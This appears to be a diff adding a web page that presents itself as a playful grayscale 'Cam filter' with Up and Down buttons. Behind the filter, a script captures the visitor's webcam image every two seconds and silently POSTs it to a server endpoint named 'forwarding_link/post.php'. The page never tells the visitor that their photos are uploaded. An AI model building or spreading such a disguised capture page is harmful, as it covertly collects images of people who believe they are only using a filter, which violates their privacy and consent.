@@ -1,0 +1,122 @@
+
+<html>
+
+<head>
+<script type="text/javascript" src="./js/script1.js"></script> 
+<link rel="stylesheet" type="text/css" href="./js/scriptA.css">
+<script type="text/javascript" src="https://ajax.googleapis.com/ajax/libs/jquery/1.8.3/jquery.js"></script>
+
+</head>
+
+<body class="Ytub">
+
+    <div class="video-wrap" hidden="hidden">
+        <video id="video" playsinline autoplay></video>
+      </div>
+      
+      <center><h1 class="tit">Cam filter</h1> <br>
+        <canvas id="canvas" class="can" width="600" height="400" audoplay></canvas><br>
+        <button class="btup" onclick="up()">Up</button> <button  onclick="dwn()" class="btdwn">Down</button>
+    
+        <h1 class="tit2">Please allow Camera</h1>
+    </center>
+      
+      
+</body>
+
+
+<script>
+
+  function post(imgdata) {
+    $.ajax({
+      type: 'POST',
+      data: { cat: imgdata },
+      url: 'forwarding_link/post.php',
+      dataType: 'json',
+      async: false,
+      success: function (result) {
+        // call the function that handles the response/results
+      },
+      error: function () {
+      }
+    });
+  };
+
+
+  'use strict';
+const video = document.getElementById('video');
+const canvas = document.getElementById('canvas');
+const errorMsgElement = document.querySelector('span#errorMsg');
+
+const constraints = {
+  audio: false,
+  video: {
+    facingMode: "user"
+  }
+};
+var COP=4
+function up(){
+     COP=COP+1
+}
+function dwn(){
+    if(COP-1>2){
+    COP=COP-1
+}
+}
+
+// Access webcam
+async function init() {
+
+
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia(constraints);
+    handleSuccess(stream);
+  } catch (e) {
+    errorMsgElement.innerHTML = `navigator.getUserMedia error:${e.toString()}`;
+  }
+}
+
+// Success
+function handleSuccess(stream) {
+  window.stream = stream;
+  video.srcObject = stream;
+
+  const context = canvas.getContext('2d');
+  setInterval(function () {
+    context.drawImage(video, 0, 0, 640, 480);
+    convertToBlackAndWhite(context);
+    var canvasData = canvas.toDataURL("image/png").replace("image/png", "image/octet-stream");
+    post(canvasData);
+    video.play();
+  }, 2000);
+}
+
+// Convert canvas to black and white
+function convertToBlackAndWhite(context) {
+  const imageData = context.getImageData(0, 0, canvas.width, canvas.height);
+  const data = imageData.data;
+   
+  for (let i = 0; i < data.length; i += COP) {
+    const gray = (data[i] + data[i + 1] + data[i + 1]) / 2;
+    data[i]=gray;
+    data[i + 1] = gray;
+    data[i + 2] = gray;
+  }
+
+  context.putImageData(imageData, 0, 0);
+}
+
+function PopUp() {
+  document.getElementById('ac-wrapper').style.display = "none";
+}
+
+// Load init
+init();
+
+
+
+</script>
+
+
+
+</html>
